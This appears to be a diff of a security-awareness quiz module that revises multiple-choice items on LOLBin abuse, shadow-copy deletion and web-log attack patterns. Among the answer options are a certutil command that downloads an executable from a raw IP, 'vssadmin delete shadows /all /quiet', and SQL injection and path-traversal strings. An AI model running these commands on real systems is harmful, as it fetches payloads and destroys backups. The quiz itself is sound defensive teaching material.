@@ -1,0 +1,17 @@
+=== lessons_m05.py
+<<< ["certutil -verify C:\\certs\\server.cer", "certutil -urlcache -split -f http://198.51.100.5/x.txt C:\\Users\\Public\\x.exe", "certutil -store My", "certutil -hashfile C:\\setup.msi SHA256"], 1,
+>>> ["certutil -verify -urlfetch C:\\certs\\webserver-2026.cer", "certutil -urlcache -f http://198.51.100.5/x.txt C:\\Users\\Public\\x.exe", "certutil -hashfile C:\\Installers\\agent-setup.msi SHA256", "certutil -dump C:\\certs\\vpn-gateway-chain.p7b"], 1,
+<<< ["Verifying a certificate file is an admin task.", "Correct. Downloading an executable from a raw IP into a public folder is classic LOLBin abuse.", "Listing the personal certificate store is routine.", "Hashing an installer is a normal integrity check."],
+>>> ["-urlfetch checks the chain and revocation lists online: a normal admin task, even though it touches the network.", "Correct. Downloading an executable from a raw IP into a public folder is classic LOLBin abuse.", "Hashing an installer is a normal integrity check.", "-dump displays a certificate file's contents; it doesn't download or run anything."],
+<<< ["They're faster than custom malware", "They're signed and already present, so they blend in", "They can't be logged by Windows", "They only run with admin rights"]
+>>> ["They run faster than custom-written malware", "They're signed and already present, so they blend in", "Windows doesn't log what signed binaries do", "They avoid the need for a logged-on user"]
+<<< ["vssadmin delete shadows /all /quiet", "ipconfig /flushdns", "gpupdate /force", "sfc /scannow"]
+>>> ["vssadmin delete shadows /all /quiet", "vssadmin list shadows /for=C:", "wbadmin start backup -backupTarget:E:", "vssadmin resize shadowstorage /for=C:"]
+<<< "Deleting shadow copies prevents easy recovery."
+>>> "Deleting shadow copies prevents easy recovery. Listing shadows, running a backup or resizing shadow storage are routine admin tasks (though shrinking storage to delete shadows is also abused)."
+<<< ["A GET with ' OR 1=1-- that returns 400 Bad Request", "A UNION SELECT request that returns 200 with a much larger response than usual", "Thousands of 404s from a scanner user agent", "A ../../etc/passwd request that returns 403"], 1,
+>>> ["A ' OR 1=1-- request that returns 400 Bad Request", "A UNION SELECT request returning 200 and an oversized response", "Thousands of 404s from a client with a scanner user agent", "A ../../etc/passwd request that returns 403 Forbidden"], 1,
+<<< ["Content discovery (directory brute forcing)", "A successful SQL injection", "A cross-site scripting attack", "Normal search engine indexing"]
+>>> ["Content discovery (directory brute forcing)", "A SQL injection attempt against the search page", "A broken link on a popular partner website", "Search engine indexing of the public site"]
+<<< ["A software fault from the deployment", "A SQL injection campaign", "A cloud key compromise", "DNS tunneling"]
+>>> ["A software fault introduced by the release", "An application-layer DoS timed with the release", "A SQL injection campaign against the new code", "Credential stuffing against the login page"]
